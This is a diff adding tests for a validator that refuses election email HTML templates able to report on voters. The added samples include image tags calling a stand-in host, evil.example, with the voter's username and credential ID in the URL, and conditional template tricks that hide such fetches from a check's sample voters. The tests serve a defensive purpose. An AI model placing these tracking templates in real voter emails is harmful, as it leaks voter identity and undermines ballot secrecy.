@@ -27,7 +27,32 @@ TRACKING_HTML = (
     "{% if username|length > 3 %}<img src=\"https://x/p.png\">{% endif %}",
 )
 
+# Each is false (or silent) for the check's fake voters but changes what a real voter's email holds.
+BRANCHING_HTML = (
+    '{% if username|length != 24 %}<img src="https://evil.example/t?u={{ username }}&c={{ credential_public_id }}">{% endif %}',
+    '{% if username != "aaaaaaaaaaaaaaaaaaaaaaaa" %}<img src="https://evil.example/t.png">{% endif %}',
+    '{% if ballot_hash == "x" %}a{% elif credential_public_id %}b{% endif %}',
+    '{% if full_name %}<p>hi</p>{% else %}<img src="https://x/t.gif">{% endif %}',
+    "{% if username and email %}a{% endif %}",
+    '{% if username == "alice" %}a{% endif %}',
+    "{% if username|length %}a{% endif %}",
+    '{% if not email %}<img src="https://evil.example/t.png">{% endif %}',
+    '{% firstof username "x" %}',
+    '{% with u=username %}{% if u|length != 24 %}<img src="https://evil.example/t.png">{% endif %}{% endwith %}',
+    "{% for c in username %}{{ c }}{% endfor %}",
+    "{{ username|slice:':3' }}",
+    "{{ username|first }}",
+    "{{ credential_public_id|length }}",
+    "{{ username.0 }}",
+    "{% ifchanged username %}a{% endifchanged %}",
+    "{% regroup username by x as y %}",
+    "{% now 'Y' as year %}{{ email|default:year }}",
+)
+
 ACCEPTABLE_HTML = (
+    "{% if username %}Hello {{ username }}{% else %}Hello{% endif %}",
+    "{% if not username or election_name %}a{% endif %}",
+    "{% if election_name %}<p>{{ election_name }}</p>{% endif %}<p>{{ full_name|escape }}</p>",
     "<p>Hello {{ full_name }}, your credential is {{ credential_public_id }}.</p>",
     '<a href="{{ vote_url_with_credential_fragment }}">Vote</a>',
     '<a href="{{ vote_url }}">Vote</a> <a href="https://almalinux.org/">almalinux.org</a>',
@@ -40,6 +65,11 @@ ACCEPTABLE_HTML = (
 class ElectionEmailTrackingCheckTests(TestCase):
     def test_html_that_renders_to_a_remote_fetch_or_a_voter_specific_attribute_is_refused(self) -> None:
         for html in TRACKING_HTML:
+            with self.subTest(html=html), self.assertRaisesRegex(ValueError, "could report"):
+                validate_election_email_html(html)
+
+    def test_html_that_branches_on_or_transforms_voter_values_is_refused(self) -> None:
+        for html in BRANCHING_HTML:
             with self.subTest(html=html), self.assertRaisesRegex(ValueError, "could report"):
                 validate_election_email_html(html)
 
@@ -61,6 +91,19 @@ class ElectionEmailTrackingCheckTests(TestCase):
         ):
             with self.subTest(name=name):
                 validate_election_email_html(EmailTemplate.objects.get(name=name).html_content)
+
+    def test_a_layout_that_branches_on_a_voter_value_refuses_an_otherwise_clean_body(self) -> None:
+        # Not visible to the two renders: the condition is false for both sample voters.
+        EmailTemplate.objects.update_or_create(
+            name=EMAIL_LAYOUT_TEMPLATE_NAME,
+            defaults={
+                "html_content": '{% if username|length != 24 %}<img src="https://x/t.png">{% endif %}'
+                "{% block content %}{% endblock %}"
+            },
+        )
+
+        with self.assertRaisesRegex(ValueError, "could report"):
+            validate_election_email_html(f'{{% extends "{EMAIL_LAYOUT_TEMPLATE_NAME}" %}}{{% block content %}}hi{{% endblock %}}')
 
     def test_the_layout_an_email_extends_is_checked_too(self) -> None:
         EmailTemplate.objects.update_or_create(
